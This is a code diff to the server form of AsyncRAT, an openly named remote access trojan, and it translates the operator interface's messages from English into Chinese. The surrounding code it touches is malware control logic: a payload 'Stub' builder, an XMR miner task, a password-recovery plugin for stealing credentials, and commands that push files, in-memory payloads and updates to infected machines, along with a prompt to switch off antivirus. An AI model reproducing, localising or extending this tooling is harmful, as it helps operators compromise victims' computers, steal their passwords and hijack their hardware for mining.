@@ -1,4 +1,4 @@
-﻿using System;
+using System;
 using System.Windows.Forms;
 using Server.MessagePack;
 using Server.Connection;
@@ -57,12 +57,12 @@ namespace Server
             {
                 if (!File.Exists(Path.Combine(Application.StartupPath, Path.GetFileName(Application.ExecutablePath) + ".config")))
                 {
-                    MessageBox.Show("Missing " + Path.GetFileName(Application.ExecutablePath) + ".config");
+                    MessageBox.Show("缺少 " + Path.GetFileName(Application.ExecutablePath) + ".config");
                     Environment.Exit(0);
                 }
 
                 if (!File.Exists(Path.Combine(Application.StartupPath, "Stub\\Stub.exe")))
-                    MessageBox.Show("Stub not found! unzip files again and make sure your AV is OFF");
+                    MessageBox.Show("未找到桩文件！请重新解压并确保已关闭杀毒软件");
 
                 if (!Directory.Exists(Path.Combine(Application.StartupPath, "Stub")))
                     Directory.CreateDirectory(Path.Combine(Application.StartupPath, "Stub"));
@@ -1350,7 +1350,7 @@ namespace Server
         private void bUILDERToolStripMenuItem_Click(object sender, EventArgs e)
         {
 #if DEBUG
-            MessageBox.Show("You can't build using a 'debug' version, Please use the 'release' version", "AsyncRAT | Builder", MessageBoxButtons.OK, MessageBoxIcon.Error);
+            MessageBox.Show("无法使用 'debug' 版本进行构建，请使用 'release' 版本", "AsyncRAT | 生成器", MessageBoxButtons.OK, MessageBoxIcon.Error);
             return;
 #endif
             using (FormBuilder formBuilder = new FormBuilder())
@@ -1528,7 +1528,7 @@ namespace Server
                         msgpack.ForcePathObject("Msgpack").SetAsBytes(packet.Encode2Bytes());
 
                         ListViewItem lv = new ListViewItem();
-                        lv.Text = "Miner XMR";
+                        lv.Text = "XMR 矿工";
                         lv.SubItems.Add("0");
                         lv.ToolTipText = Guid.NewGuid().ToString();
                         listView4.Items.Add(lv);
@@ -1565,7 +1565,7 @@ namespace Server
                 msgpack.ForcePathObject("Dll").AsString = (GetHash.GetChecksum(@"Plugins\Recovery.dll"));
 
                 ListViewItem lv = new ListViewItem();
-                lv.Text = "Recovery Password";
+                lv.Text = "密码恢复";
                 lv.SubItems.Add("0");
                 lv.ToolTipText = Guid.NewGuid().ToString();
                 listView4.Items.Add(lv);
@@ -1599,7 +1599,7 @@ namespace Server
                     msgpack.ForcePathObject("Msgpack").SetAsBytes(packet.Encode2Bytes());
 
                     ListViewItem lv = new ListViewItem();
-                    lv.Text = "SendFile: " + Path.GetFileName(openFileDialog.FileName);
+                    lv.Text = "发送文件: " + Path.GetFileName(openFileDialog.FileName);
                     lv.SubItems.Add("0");
                     lv.ToolTipText = Guid.NewGuid().ToString();
 
@@ -1649,7 +1649,7 @@ namespace Server
                     }
 
                     ListViewItem lv = new ListViewItem();
-                    lv.Text = "SendMemory: " + Path.GetFileName(formSend.toolStripStatusLabel1.Tag.ToString());
+                    lv.Text = "内存发送: " + Path.GetFileName(formSend.toolStripStatusLabel1.Tag.ToString());
                     lv.SubItems.Add("0");
                     lv.ToolTipText = Guid.NewGuid().ToString();
 
@@ -1704,7 +1704,7 @@ namespace Server
                     msgpack.ForcePathObject("Msgpack").SetAsBytes(packet.Encode2Bytes());
 
                     ListViewItem lv = new ListViewItem();
-                    lv.Text = "Update: " + Path.GetFileName(openFileDialog.FileName);
+                    lv.Text = "更新: " + Path.GetFileName(openFileDialog.FileName);
                     lv.SubItems.Add("0");
                     lv.ToolTipText = Guid.NewGuid().ToString();
 
